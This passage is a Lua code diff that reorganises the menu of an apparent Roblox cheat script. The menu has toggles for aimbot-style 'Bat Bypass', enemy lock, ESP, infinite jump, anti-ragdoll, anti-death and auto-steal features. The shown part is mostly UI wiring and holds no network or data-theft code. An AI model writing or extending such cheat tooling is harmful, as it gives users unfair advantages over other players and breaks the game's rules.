+            update(useVenixCarryEngine and "Carry Boost" or "Direct")
+            if _G.__RivalHubRefreshSpeedEngine then _G.__RivalHubRefreshSpeedEngine() end
         end)
     end
-    autoSwingSetVisual = mkToggle(mainPage, "Auto Swing", function(on)
-        autoSwingEnabled = on
-        saveAllSettings()
+    MVPUI.carrySetter = mkToggle(speedPage, "Auto Carry", function(on)
+        MVPVenixCarry:setSoftStealEnabled(on)
+        -- Keep Speed Motor as-is (Direct stays Direct until a real grab applies Auto Carry speed)
+        if MVPUI.motorLabel then MVPUI.motorLabel.Text = useVenixCarryEngine and "Carry Boost" or "Direct" end
+        if refreshSpeedModeLabel then refreshSpeedModeLabel() end
+        if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+        if _G.__RivalHubRefreshSpeedEngine then _G.__RivalHubRefreshSpeedEngine() end
     end)
-    if autoSwingSetVisual then autoSwingSetVisual(autoSwingEnabled) end
+    do
+        local row = mkRow(speedPage, 46); mkLabel(row, "Auto Carry Speed")
+        MVPUI.carrySpeedBox = mkBox(row, MVPVenixCarry.softStealSpeed, 60, 72, function(v)
+            MVPVenixCarry:setSoftStealSpeed(v); MVPUI.carrySpeedBox.Text = tostring(MVPVenixCarry.softStealSpeed)
+        end)
+    end
+    do
+        local row = mkRow(speedPage, 46); mkLabel(row, "Auto Carry Radius")
+        MVPUI.carryRadiusBox = mkBox(row, MVPVenixCarry.softStealRadius, 60, 72, function(v)
+            MVPVenixCarry:setSoftStealRadius(v); MVPUI.carryRadiusBox.Text = tostring(MVPVenixCarry.softStealRadius)
+        end)
+    end
+    mkSect(speedPage, "Auto TP")
+    autoTpSetVisual = mkToggle(speedPage, "Auto TP Down", function(on)
+        setAutoTpDown(on)
+    end)
+    do
+        local row = mkRow(speedPage, 42); mkLabel(row, "Auto TP Height")
+        mkBox(row, autoTpHeight, 50, 56, function(v)
+            autoTpHeight = math.clamp(tonumber(v) or 20, 0, 500)
+        end)
+    end
+    autoTpSetVisual(autoTpDownEnabled)
 
-    bodyLockSetVisual = mkToggle(mainPage, "Lock Enemy", function(on)
+    mkSect(speedPage, "Infinite Jump")
+    infJumpSetVisual = mkToggle(speedPage, "Infinite Jump", function(on)
+        if on then InfiniteJump.start() else InfiniteJump.stop() end
+    end)
+    do
+        local row = mkRow(speedPage, 42)
+        mkLabel(row, "Jump Mode")
+        local modeBtn = Instance.new("TextButton", row)
+        modeBtn.Size = UDim2.new(0, 100, 0, 32)
+        modeBtn.Position = UDim2.new(1, -108, 0.5, -16)
+        modeBtn.BackgroundColor3 = INP
+        modeBtn.BackgroundTransparency = 0.4
+        modeBtn.BorderSizePixel = 0
+        modeBtn.Text = "HOLD"
+        modeBtn.TextColor3 = WHITE
+        modeBtn.Font = Enum.Font.GothamBold
+        modeBtn.TextSize = 11
+        modeBtn.ZIndex = 8
+        Instance.new("UICorner", modeBtn).CornerRadius = UDim.new(0, 6)
+        infJumpModeBtn = modeBtn
+        modeBtn.Activated:Connect(function()
+            local nextMode = InfiniteJump.mode == "hold" and "manual" or "hold"
+            InfiniteJump.setMode(nextMode)
+            modeBtn.Text = string.upper(nextMode)
+            if InfiniteJump.enabled then InfiniteJump.stop(); InfiniteJump.start() end
+            pcall(saveAllSettings, true)
+        end)
+    end
+
+    mkSect(speedPage, "Utility")
+    mkAction(speedPage, "Clean", cleanMvpArtifacts)
+
+    local combatPage = contentPages["Custom"]
+
+    mkSect(combatPage, "Attack")
+    autoBatSetVisual = mkToggle(combatPage, "Bat Bypass", function(on)
+        if on then enableAutoBat() else disableAutoBat() end
+        if mobSetAutoBat then mobSetAutoBat(on) end
+        pcall(saveAllSettings, true)
+    end)
+    do local row = mkRow(combatPage, 42); mkLabel(row, "Bypass Speed"); batSpeedBox = mkBox(row, BYPASS_AIMBOT_SPEED, 50, 56, function(v) if v == v and v > 0 and v < math.huge then BAT_AIMBOT_SPEED = v; BYPASS_AIMBOT_SPEED = v; State.bypassBatSpeed = v; saveAllSettings() end end) end
+
+    mkSect(combatPage, "Targeting")
+    bodyLockSetVisual = mkToggle(combatPage, "Lock Enemy", function(on)
         bodyLockEnabled = on
         if on then
             if _blSuppressCount == 0 then startBodyLock() end
@@ -6547,22 +9804,26 @@ function buildGui()
         end
     end)
     do
-        local row = mkRow(mainPage, 42)
+        local row = mkRow(combatPage, 42)
         mkLabel(row, "Lock Enemy Range")
         bodyLockRangeBox = mkBox(row, bodyLockRange, 50, 56, function(v)
             if v and v > 0 then
                 bodyLockRange = _clamp(_floor(v), 5, 200)
                 if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
-                saveAllSettings()
             end
         end)
     end
 
-    setBatCounterVisual = mkToggle(mainPage, "Bat Counter", function(on)
+    mkSect(combatPage, "Counters")
+    setBatCounterVisual = mkToggle(combatPage, "Bat Counter", function(on)
         batCounterEnabled = on
         if on then startBatCounter() else stopBatCounter() end
     end)
-    setMedusaVisual = mkToggle(mainPage, "Medusa Counter", function(on)
+    setBatCounterV2Visual = mkToggle(combatPage, "Bat Counter V2", function(on)
+        batCounterV2Enabled = on
+        if on then startBatCounterV2() else stopBatCounterV2() end
+    end)
+    setMedusaVisual = mkToggle(combatPage, "Medusa Counter", function(on)
         medusaCounterEnabled = on
         if on then
             if LP.Character then setupMedusaCounter(LP.Character) else stopMedusaCounter() end
@@ -6572,7 +9833,90 @@ function buildGui()
         if setMedusaVisual then setMedusaVisual(on) end
     end)
 
-    dropBrainrotSetVisual = mkToggle(mainPage, "Drop Brainrot", function(on)
+    mkSect(combatPage, "Ragdoll")
+    do
+        local row = mkRow(combatPage, 42)
+        mkLabel(row, "Anti Ragdoll")
+        local INP2 = Color3.fromRGB(22, 22, 26)
+        local WHITE2 = Color3.fromRGB(245, 245, 250)
+        local ACTIVE_COLOR = Color3.fromRGB(80, 60, 160)
+        local btnContainer = Instance.new("Frame", row)
+        btnContainer.Size = UDim2.new(0, 118, 0, 26)
+        btnContainer.Position = UDim2.new(1, -126, 0.5, -13)
+        btnContainer.BackgroundTransparency = 1
+        btnContainer.ZIndex = 8
+        local v1Btn = Instance.new("TextButton", btnContainer)
+        v1Btn.Size = UDim2.new(0, 56, 1, 0)
+        v1Btn.Position = UDim2.new(0, 0, 0, 0)
+        v1Btn.BackgroundColor3 = antiRagdollMode == "v1" and ACTIVE_COLOR or INP2
+        v1Btn.BackgroundTransparency = 0.1
+        v1Btn.BorderSizePixel = 0
+        v1Btn.Text = "V1"
+        v1Btn.TextColor3 = WHITE2
+        v1Btn.Font = Enum.Font.GothamBold
+        v1Btn.TextSize = 11
+        v1Btn.AutoButtonColor = false
+        v1Btn.ZIndex = 9
+        Instance.new("UICorner", v1Btn).CornerRadius = UDim.new(0, 7)
+        local v2Btn = Instance.new("TextButton", btnContainer)
+        v2Btn.Size = UDim2.new(0, 56, 1, 0)
+        v2Btn.Position = UDim2.new(0, 62, 0, 0)
+        v2Btn.BackgroundColor3 = antiRagdollMode == "v2" and ACTIVE_COLOR or INP2
+        v2Btn.BackgroundTransparency = 0.1
+        v2Btn.BorderSizePixel = 0
+        v2Btn.Text = "V2"
+        v2Btn.TextColor3 = WHITE2
+        v2Btn.Font = Enum.Font.GothamBold
+        v2Btn.TextSize = 11
+        v2Btn.AutoButtonColor = false
+        v2Btn.ZIndex = 9
+        Instance.new("UICorner", v2Btn).CornerRadius = UDim.new(0, 7)
+        local function refreshRagBtns()
+            v1Btn.BackgroundColor3 = antiRagdollMode == "v1" and ACTIVE_COLOR or INP2
+            v2Btn.BackgroundColor3 = antiRagdollMode == "v2" and ACTIVE_COLOR or INP2
+        end
+        v1Btn.MouseButton1Click:Connect(function()
+            if antiRagdollMode == "v1" then
+                setAntiRagdollMode("off")
+            else
+                setAntiRagdollMode("v1")
+            end
+            refreshRagBtns()
+            pcall(saveAllSettings, true)
+        end)
+        v2Btn.MouseButton1Click:Connect(function()
+            if antiRagdollMode == "v2" then
+                setAntiRagdollMode("off")
+            else
+                setAntiRagdollMode("v2")
+            end
+            refreshRagBtns()
+            pcall(saveAllSettings, true)
+        end)
+        _G.updateAntiRagdollUI = function(mode) refreshRagBtns() end
+        setAntiRagVisual = function(on) if not on then setAntiRagdollMode("off"); refreshRagBtns() end end
+    end
+
+    setAntiDieVisual = mkToggle(combatPage, "Anti Die", function(on)
+        antiDieEnabled = on
+        if on then AntiDieModule.start() else AntiDieModule.stop() end
+        saveAllSettings()
+    end)
+    if setAntiDieVisual then setAntiDieVisual(antiDieEnabled) end
+
+    setUnwalkVisual = mkToggle(combatPage, "Unwalk", function(on)
+        unwalkEnabled = on
+        if on then startUnwalk() else stopUnwalk() end
+    end)
+    setAntiFlingVisual = mkToggle(combatPage, "Anti Fling", function(on)
+        antiFlingEnabled = on
+        if on then startAntiFling() else stopAntiFling() end
+        saveAllSettings()
+    end)
+    if setAntiFlingVisual then setAntiFlingVisual(antiFlingEnabled) end
+
+    mkSect(combatPage, "Drop")
+    dropBrainrotSetVisual = mkToggle(combatPage, "Drop Brainrot", function(on)
         if on then
             executeDropWithToggle(function(v)
                 dropBrainrotSetVisual(v)
@@ -6580,41 +9924,210 @@ function buildGui()
             end)
         end
     end)
+    setDropVisual = dropBrainrotSetVisual
     do
-        local row = mkRow(mainPage, 42)
+        local row = mkRow(combatPage, 42)
         mkLabel(row, "Drop Mode")
-        dropModeBtnRef = mkSelector(row, dropMode == 1 and "Fling" or "Jump Drop", function()
+        local INP2 = Color3.fromRGB(22, 22, 26)
+        local WHITE2 = Color3.fromRGB(245, 245, 250)
+        local btnContainer = Instance.new("Frame", row)
+        btnContainer.Size = UDim2.new(0, 118, 0, 26)
+        btnContainer.Position = UDim2.new(1, -126, 0.5, -13)
+        btnContainer.BackgroundTransparency = 1
+        btnContainer.ZIndex = 8
+        local flingBtn = Instance.new("TextButton", btnContainer)
+        flingBtn.Size = UDim2.new(0, 56, 1, 0)
+        flingBtn.Position = UDim2.new(0, 0, 0, 0)
+        flingBtn.BackgroundColor3 = dropMode == 1 and Color3.fromRGB(80, 60, 160) or INP2
+        flingBtn.BackgroundTransparency = 0.1
+        flingBtn.BorderSizePixel = 0
+        flingBtn.Text = "Fling"
+        flingBtn.TextColor3 = WHITE2
+        flingBtn.Font = Enum.Font.GothamBold
+        flingBtn.TextSize = 10
+        flingBtn.AutoButtonColor = false
+        flingBtn.ZIndex = 9
+        Instance.new("UICorner", flingBtn).CornerRadius = UDim.new(0, 7)
+        local jumpBtn = Instance.new("TextButton", btnContainer)
+        jumpBtn.Size = UDim2.new(0, 56, 1, 0)
+        jumpBtn.Position = UDim2.new(0, 62, 0, 0)
+        jumpBtn.BackgroundColor3 = dropMode == 2 and Color3.fromRGB(80, 60, 160) or INP2
+        jumpBtn.BackgroundTransparency = 0.1
+        jumpBtn.BorderSizePixel = 0
+        jumpBtn.Text = "Jump"
+        jumpBtn.TextColor3 = WHITE2
+        jumpBtn.Font = Enum.Font.GothamBold
+        jumpBtn.TextSize = 10
+        jumpBtn.AutoButtonColor = false
+        jumpBtn.ZIndex = 9
+        Instance.new("UICorner", jumpBtn).CornerRadius = UDim.new(0, 7)
+        dropModeBtnRef = flingBtn -- compatibilidad
+        local function refreshDropBtns()
+            flingBtn.BackgroundColor3 = dropMode == 1 and Color3.fromRGB(80, 60, 160) or INP2
+            jumpBtn.BackgroundColor3 = dropMode == 2 and Color3.fromRGB(80, 60, 160) or INP2
+        end
+        flingBtn.MouseButton1Click:Connect(function()
             if dropActive then stopDropBrainrot() end
-            dropMode = dropMode == 1 and 2 or 1
-            dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop"
-            saveAllSettings()
+            dropMode = 1
+            refreshDropBtns()
+            pcall(saveAllSettings, true)
+        end)
+        jumpBtn.MouseButton1Click:Connect(function()
+            if dropActive then stopDropBrainrot() end
+            dropMode = 2
+            refreshDropBtns()
+            pcall(saveAllSettings, true)
         end)
     end
 
-    tpDownSetVisual = mkToggle(mainPage, "TP Down", function(on)
-        if on then
-            pcall(doTpDown)
-            task.delay(0.35, function() if tpDownSetVisual then tpDownSetVisual(false) end end)
-        end
-    end)
-    instaResetSetVisual = mkToggle(mainPage, "Insta Reset", function(on)
-        if on then
-            if triggerInstaReset then pcall(triggerInstaReset) end
-            task.delay(0.35, function() if instaResetSetVisual then instaResetSetVisual(false) end end)
-        end
-    end)
+    mkSect(combatPage, "Utility")
+    mkAction(combatPage, "Instant Reset", instantReset)
 
+    local visualPage = contentPages["Visual"]
 
+    mkSect(visualPage, "Effects")
+    setVividVisual = mkToggle(visualPage, "Vivid Graphics", function(on)
+        toggleVividGraphics(on)
+        if setVividVisual then setVividVisual(on) end
+    end)
+    if setVividVisual then setVividVisual(vividGraphicsEnabled) end
     do
-        local row = mkRow(mainPage, 42)
-        row.BackgroundColor3 = Color3.fromRGB(28, 28, 28)
-        row:SetAttribute("ORSKeepBackground", true)
+        local row = mkRow(visualPage, 42)
+        mkLabel(row, "Stretch Rez")
+        local stretchPill, stretchDot = mkPill(row, 48)
+        local stretchOn = false
+        local function setStretch(s)
+            stretchOn = s
+            animPill(stretchPill, stretchDot, s)
+            if s then enableStretch() else disableStretch() end
+            stretchEnabled = s
+        end
+        local stretchClk = Instance.new("TextButton", stretchPill)
+        stretchClk.Size = UDim2.new(1,0,1,0)
+        stretchClk.BackgroundTransparency = 1
+        stretchClk.Text = ""
+        stretchClk.AutoButtonColor = false
+        stretchClk.ZIndex = 10
+        stretchClk.MouseButton1Click:Connect(function() setStretch(not stretchOn) end)
+        _G.stretchToggleSetter = setStretch
+    end
+    setAntiLagVisual = mkToggle(visualPage, "Anti Lag", function(on)
+        if on then enableAntiLag() else disableAntiLag() end
+        antiLagEnabled = on == true
+        pcall(saveAllSettings, true)
+    end)
+    do
+        local row = mkRow(visualPage, 42)
+        mkLabel(row, "Sky Theme")
+        local container = Instance.new("Frame", row)
+        container.Size = UDim2.new(0, 160, 1, 0)
+        container.Position = UDim2.new(1, -168, 0, 0)
+        container.BackgroundTransparency = 1
+        container.ZIndex = 8
+        local leftBtn = Instance.new("TextButton", container)
+        leftBtn.Size = UDim2.new(0, 28, 0, 26)
+        leftBtn.Position = UDim2.new(0, 0, 0.5, -13)
+        leftBtn.BackgroundColor3 = INP
+        leftBtn.BackgroundTransparency = 0.10
+        leftBtn.BorderSizePixel = 0
+        leftBtn.Text = "<"
+        leftBtn.TextColor3 = WHITE
+        leftBtn.Font = Enum.Font.GothamBold
+        leftBtn.TextSize = 13
+        leftBtn.AutoButtonColor = false
+        leftBtn.ZIndex = 9
+        Instance.new("UICorner", leftBtn).CornerRadius = UDim.new(0, 6)
+        skySelectorLabel = Instance.new("TextLabel", container)
+        skySelectorLabel.Size = UDim2.new(0, 96, 0, 26)
+        skySelectorLabel.Position = UDim2.new(0.5, -48, 0.5, -13)
+        skySelectorLabel.BackgroundTransparency = 1
+        skySelectorLabel.Text = skyTheme
+        skySelectorLabel.TextColor3 = WHITE
+        skySelectorLabel.Font = Enum.Font.GothamBold
+        skySelectorLabel.TextSize = 11
+        skySelectorLabel.TextXAlignment = Enum.TextXAlignment.Center
+        skySelectorLabel.ZIndex = 9
+        local rightBtn = Instance.new("TextButton", container)
+        rightBtn.Size = UDim2.new(0, 28, 0, 26)
+        rightBtn.Position = UDim2.new(1, -28, 0.5, -13)
+        rightBtn.BackgroundColor3 = INP
+        rightBtn.BackgroundTransparency = 0.10
+        rightBtn.BorderSizePixel = 0
+        rightBtn.Text = ">"
+        rightBtn.TextColor3 = WHITE
+        rightBtn.Font = Enum.Font.GothamBold
+        rightBtn.TextSize = 13
+        rightBtn.AutoButtonColor = false
+        rightBtn.ZIndex = 9
+        Instance.new("UICorner", rightBtn).CornerRadius = UDim.new(0, 6)
+        local function updateSkySelector(direction)
+            local idx = 1
+            for i, name in ipairs(SKY_PRESETS_LIST) do
+                if name == skyTheme then idx = i; break end
+            end
+            local newIdx = idx + direction
+            if newIdx < 1 then newIdx = #SKY_PRESETS_LIST end
+            if newIdx > #SKY_PRESETS_LIST then newIdx = 1 end
+            local name = SKY_PRESETS_LIST[newIdx]
+            skyTheme = name
+            pcall(applyCustomSky, name)
+            if skySelectorLabel then skySelectorLabel.Text = name end
+            pcall(saveAllSettings, true)
+        end
+        leftBtn.MouseButton1Click:Connect(function() updateSkySelector(-1) end)
+        rightBtn.MouseButton1Click:Connect(function() updateSkySelector(1) end)
+    end
+
+    mkSect(visualPage, "Character")
+    do
+        local row = mkRow(visualPage, 42)
         mkLabel(row, "Anim Pack")
         local currentIndex = 1
         for i, entry in ipairs(ANIM_PACK_ORDER) do
             if entry[2] == currentAnimPack then currentIndex = i; break end
         end
-        animSelectorLabel = mkSelector(row, ANIM_PACK_ORDER[currentIndex][2], function(direction)
+        local container = Instance.new("Frame", row)
+        container.Size = UDim2.new(0, 160, 1, 0)
+        container.Position = UDim2.new(1, -168, 0, 0)
+        container.BackgroundTransparency = 1
+        container.ZIndex = 8
+        local leftBtn = Instance.new("TextButton", container)
+        leftBtn.Size = UDim2.new(0, 28, 0, 26)
+        leftBtn.Position = UDim2.new(0, 0, 0.5, -13)
+        leftBtn.BackgroundColor3 = INP
+        leftBtn.BackgroundTransparency = 0.10
+        leftBtn.BorderSizePixel = 0
+        leftBtn.Text = "<"
+        leftBtn.TextColor3 = WHITE
+        leftBtn.Font = Enum.Font.GothamBold
+        leftBtn.TextSize = 13
+        leftBtn.AutoButtonColor = false
+        leftBtn.ZIndex = 9
+        Instance.new("UICorner", leftBtn).CornerRadius = UDim.new(0, 6)
+        animSelectorLabel = Instance.new("TextLabel", container)
+        animSelectorLabel.Size = UDim2.new(0, 80, 0, 26)
+        animSelectorLabel.Position = UDim2.new(0.5, -40, 0.5, -13)
+        animSelectorLabel.BackgroundTransparency = 1
+        animSelectorLabel.Text = ANIM_PACK_ORDER[currentIndex][2]
+        animSelectorLabel.TextColor3 = WHITE
+        animSelectorLabel.Font = Enum.Font.GothamBold
+        animSelectorLabel.TextSize = 12
+        animSelectorLabel.TextXAlignment = Enum.TextXAlignment.Center
+        animSelectorLabel.ZIndex = 9
+        local rightBtn = Instance.new("TextButton", container)
+        rightBtn.Size = UDim2.new(0, 28, 0, 26)
+        rightBtn.Position = UDim2.new(1, -28, 0.5, -13)
+        rightBtn.BackgroundColor3 = INP
+        rightBtn.BackgroundTransparency = 0.10
+        rightBtn.BorderSizePixel = 0
+        rightBtn.Text = ">"
+        rightBtn.TextColor3 = WHITE
+        rightBtn.Font = Enum.Font.GothamBold
+        rightBtn.TextSize = 13
+        rightBtn.AutoButtonColor = false
+        rightBtn.ZIndex = 9
+        Instance.new("UICorner", rightBtn).CornerRadius = UDim.new(0, 6)
+        local function updateAnimSelector(direction)
             local idx = 1
             for i, entry in ipairs(ANIM_PACK_ORDER) do
                 if entry[2] == currentAnimPack then idx = i; break end
@@ -6623,275 +10136,380 @@ function buildGui()
             if newIdx < 1 then newIdx = #ANIM_PACK_ORDER end
             if newIdx > #ANIM_PACK_ORDER then newIdx = 1 end
             local packName = ANIM_PACK_ORDER[newIdx][2]
-            if packName == "OFF" then stopAnimPack() else startAnimPack(packName) end
-            if animSelectorLabel then animSelectorLabel.Text = packName end
-            saveAllSettings()
-        end)
+            if packName == "Off" then stopAnimPack() else startAnimPack(packName) end
+        end
+        leftBtn.MouseButton1Click:Connect(function() updateAnimSelector(-1) end)
+        rightBtn.MouseButton1Click:Connect(function() updateAnimSelector(1) end)
     end
     do
-        local row = mkRow(mainPage, 42)
-        row.BackgroundColor3 = Color3.fromRGB(28, 28, 28)
-        row:SetAttribute("ORSKeepBackground", true)
-        mkLabel(row, "Body Type")
-        bodyTypeSelectorLabel = mkSelector(row, bodyTypeValue, function(direction)
-            local idx = 1
-            for i, m in ipairs(BODY_TYPE_ORDER) do if m == bodyTypeValue then idx = i; break end end
-            local newIdx = idx + direction
-            if newIdx < 1 then newIdx = #BODY_TYPE_ORDER end
-            if newIdx > #BODY_TYPE_ORDER then newIdx = 1 end
-            pcall(setBodyType, BODY_TYPE_ORDER[newIdx])
-            if bodyTypeSelectorLabel then bodyTypeSelectorLabel.Text = BODY_TYPE_ORDER[newIdx] end
-        end)
-    end
-
-    do
-        local headlessOn = cosmeticValue == "Headless" or cosmeticValue == "Both"
-        local korbloxOn = cosmeticValue == "Korblox" or cosmeticValue == "Both"
-
-        headlessSetVisual = mkToggle(mainPage, "Headless", function(on)
-            headlessOn = on
-            local mode = headlessOn and (korbloxOn and "Both" or "Headless")
-                or (korbloxOn and "Korblox" or "OFF")
-            pcall(setCosmetic, mode)
-        end)
-        korbloxSetVisual = mkToggle(mainPage, "Korblox", function(on)
-            korbloxOn = on
-            local mode = headlessOn and (korbloxOn and "Both" or "Headless")
-                or (korbloxOn and "Korblox" or "OFF")
-            pcall(setCosmetic, mode)
-        end)
-        headlessSetVisual(headlessOn)
-        korbloxSetVisual(korbloxOn)
-    end
-
-    do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Skin")
-        outfitSelectorLabel = mkSelector(row, OUTFITS[currentOutfitIndex].label, function(direction)
-            local newIndex = currentOutfitIndex + direction
-            if newIndex < 1 then newIndex = #OUTFITS end
-            if newIndex > #OUTFITS then newIndex = 1 end
-            currentOutfitIndex = newIndex
+        local row = mkRow(visualPage, 42)
+        mkLabel(row, "Outfit")
+        local container = Instance.new("Frame", row)
+        container.Size = UDim2.new(0, 160, 1, 0)
+        container.Position = UDim2.new(1, -168, 0, 0)
+        container.BackgroundTransparency = 1
+        container.ZIndex = 8
+        local leftBtn = Instance.new("TextButton", container)
+        leftBtn.Size = UDim2.new(0, 28, 0, 26)
+        leftBtn.Position = UDim2.new(0, 0, 0.5, -13)
+        leftBtn.BackgroundColor3 = INP
+        leftBtn.BackgroundTransparency = 0.10
+        leftBtn.BorderSizePixel = 0
+        leftBtn.Text = "<"
+        leftBtn.TextColor3 = WHITE
+        leftBtn.Font = Enum.Font.GothamBold
+        leftBtn.TextSize = 13
+        leftBtn.AutoButtonColor = false
+        leftBtn.ZIndex = 9
+        Instance.new("UICorner", leftBtn).CornerRadius = UDim.new(0, 6)
+        outfitSelectorLabel = Instance.new("TextLabel", container)
+        outfitSelectorLabel.Size = UDim2.new(0, 80, 0, 26)
+        outfitSelectorLabel.Position = UDim2.new(0.5, -40, 0.5, -13)
+        outfitSelectorLabel.BackgroundTransparency = 1
+        outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+        outfitSelectorLabel.TextColor3 = WHITE
+        outfitSelectorLabel.Font = Enum.Font.GothamBold
+        outfitSelectorLabel.TextSize = 12
+        outfitSelectorLabel.TextXAlignment = Enum.TextXAlignment.Center
+        outfitSelectorLabel.ZIndex = 9
+        local rightBtn = Instance.new("TextButton", container)
+        rightBtn.Size = UDim2.new(0, 28, 0, 26)
+        rightBtn.Position = UDim2.new(1, -28, 0.5, -13)
+        rightBtn.BackgroundColor3 = INP
+        rightBtn.BackgroundTransparency = 0.10
+        rightBtn.BorderSizePixel = 0
+        rightBtn.Text = ">"
+        rightBtn.TextColor3 = WHITE
+        rightBtn.Font = Enum.Font.GothamBold
+        rightBtn.TextSize = 13
+        rightBtn.AutoButtonColor = false
+        rightBtn.ZIndex = 9
+        Instance.new("UICorner", rightBtn).CornerRadius = UDim.new(0, 6)
+        local function updateOutfit(direction)
+            pcall(VX7A.stop)
+            local newIdx = currentOutfitIndex + direction
+            if newIdx < 1 then newIdx = #OUTFITS end
+            if newIdx > #OUTFITS then newIdx = 1 end
+            currentOutfitIndex = newIdx
             pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
-            if outfitSelectorLabel then
-                outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
-            end
-            saveAllSettings()
-        end)
-    end
-
-    do
-        local row = mkRow(mainPage, 35)
-        local fovLabel = mkLabel(row, "FOV")
-        fovLabel.Position = UDim2.new(0, 0, 0, 0)
-        fovLabel.Size = UDim2.new(1, 0, 1, 0)
-        fovLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
-        fovLabel.TextXAlignment = Enum.TextXAlignment.Center
-        local fovOn = false
-        local function setFov(state)
-            fovOn = state == true
-            fovEnabled = fovOn
-            paintToggleRow(row, fovLabel, fovOn)
-            if fovOn then enableFov() else disableFov() end
+            if outfitSelectorLabel then outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label end
             saveAllSettings()
         end
-        local fovClick = Instance.new("TextButton", row)
-        fovClick.Size = UDim2.new(1,0,1,0)
-        fovClick.BackgroundTransparency = 1
-        fovClick.Text = ""
-        fovClick.AutoButtonColor = false
-        fovClick.ZIndex = 12
-        hubConnect(fovClick.MouseButton1Click, function() setFov(not fovOn) end)
-        fovToggleSetter = setFov
-    end
-    setAntiLagVisual = mkToggle(mainPage, "Anti Lag", function(on)
-        if on then enableAntiLag() else disableAntiLag() end
-    end)
-    setPotatoVisual = mkToggle(mainPage, "Potato Graphics", function(on)
-        if on then enablePotatoGraphics() else disablePotatoGraphics() end
-        potatoGraphicsEnabled = on
-        saveAllSettings()
-    end)
-    if setPotatoVisual then setPotatoVisual(potatoGraphicsEnabled) end
-    setShinyVisual = mkToggle(mainPage, "Shiny Mode", function(on)
-        shinyModeEnabled = on == true
-        if shinyModeEnabled then startORSShiny() else stopORSShiny() end
-        saveAllSettings()
-    end)
-    do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Sky Theme")
-        skySelectorLabel = mkSelector(row, skyTheme, function(direction)
-            local idx = 1
-            for i, option in ipairs(SKY_PRESETS_LIST) do
-                if option == skyTheme then idx = i; break end
-            end
-            local newIdx = idx + direction
-            if newIdx < 1 then newIdx = #SKY_PRESETS_LIST end
-            if newIdx > #SKY_PRESETS_LIST then newIdx = 1 end
-            local name = SKY_PRESETS_LIST[newIdx]
-            local ok, applied = pcall(applyCustomSky, name)
-            if ok and applied then
-                skyTheme = name
-                if skySelectorLabel then skySelectorLabel.Text = name end
-            elseif skySelectorLabel then
-                skySelectorLabel.Text = skyTheme
-            end
-            saveAllSettings()
-        end)
+        leftBtn.MouseButton1Click:Connect(function() updateOutfit(-1) end)
+        rightBtn.MouseButton1Click:Connect(function() updateOutfit(1) end)
     end
 
-    setESPBoxVisual = mkToggle(mainPage, "ESP Box", function(on) toggleESPBox(on) end)
-    setESPLineVisual = mkToggle(mainPage, "ESP Line", function(on)
+    mkSect(visualPage, "Overlays")
+    setESPVIsual = mkToggle(visualPage, "Player ESP", function(on)
+        toggleESP(on)
+        -- Guarda el estado para restaurarlo al volver a ejecutar el script.
+        pcall(saveAllSettings, true)
+    end)
+    setESPLineVisual = mkToggle(visualPage, "ESP Line", function(on)
         if on then startESPLine() else stopESPLine() end
     end)
 
-    setLockUIVisual = mkToggle(mainPage, "Lock UI", function(on)
-        toggleLockUI(on)
+    local configPage = contentPages["Settings"]
+
+    mkSect(configPage, "UI")
+
+    setMobileButtonsVisual = mkToggle(configPage, "MOBILE BUTTONS", function(on)
+        mobileButtonsEnabled = on == true
+        if MobilePanel then MobilePanel.Enabled = mobileButtonsEnabled end
+        pcall(saveAllSettings, true)
     end)
+    if setMobileButtonsVisual then setMobileButtonsVisual(mobileButtonsEnabled) end
+
+    setBackgroundButtonsVisual = mkToggle(configPage, "BACKGROUND BUTTONS", function(on)
+        backgroundButtonsEnabled = on == true
+        if MVPUI.refreshMobileButtonBackgrounds then pcall(MVPUI.refreshMobileButtonBackgrounds) end
+        if MVPUI.progressArtwork then MVPUI.progressArtwork.Visible = backgroundButtonsEnabled end
+        if progressFill then progressFill.BackgroundTransparency = backgroundButtonsEnabled and 0.28 or 0 end
+        pcall(saveAllSettings, true)
+    end)
+    if setBackgroundButtonsVisual then setBackgroundButtonsVisual(backgroundButtonsEnabled) end
+
     do
-        local row = mkRow(mainPage, 42)
+        local totalCards = #backgroundImages + 1
+        local columns = 3
+        local rows = math.ceil(totalCards / columns)
+        local row = mkRow(configPage, 95 * rows)
+        row.BackgroundTransparency = 1
+        local border = row:FindFirstChildOfClass("UIStroke"); if border then border:Destroy() end
+
+        local function makeBackgroundCard(cardIndex, asset, labelText, mode)
+            local col = (cardIndex - 1) % columns
+            local line = math.floor((cardIndex - 1) / columns)
+            local card = MVPUI.new("ImageButton", row, {Size = UDim2.new(1 / columns, -6, 0, 89),
+                Position = UDim2.new(col / columns, col * 3, 0, line * 95),
+                Image = asset and ("rbxassetid://" .. asset) or "",
+                ScaleType = Enum.ScaleType.Crop, BackgroundColor3 = Color3.fromRGB(10, 12, 16),
+                BorderSizePixel = 0, AutoButtonColor = false, ClipsDescendants = true, ZIndex = 8})
+            MVPUI.round(card, 12)
+            MVPUI.stroke(card, getThemeColor(), 0.72, 1.7)
+            card:SetAttribute("BackgroundMode", mode)
+            if asset then
+                local scrim = MVPUI.new("Frame", card, {Size = UDim2.fromScale(1, 1), BackgroundColor3 = Color3.fromRGB(8, 12, 17),
+                    BackgroundTransparency = 0.6, BorderSizePixel = 0, ZIndex = 9})
+                MVPUI.round(scrim, 12)
+            end
+            local badge = MVPUI.new("Frame", card, {Name = "Selected", Size = UDim2.fromOffset(16, 16),
+                Position = UDim2.new(1, -22, 0, 6), BackgroundColor3 = getThemeColor(), BorderSizePixel = 0,
+                Visible = false, ZIndex = 10})
+            MVPUI.round(badge, 6)
+            local check = MVPUI.text(badge, "✓", UDim2.fromOffset(0, 0), UDim2.fromScale(1, 1), 11, WHITE, 11)
+            check.TextXAlignment = Enum.TextXAlignment.Center
+            local label = MVPUI.text(card, labelText,
+                UDim2.new(0, 8, 1, -25), UDim2.new(1, -12, 0, 19), 9, WHITE, 10)
+            label.Font = Enum.Font.GothamBold
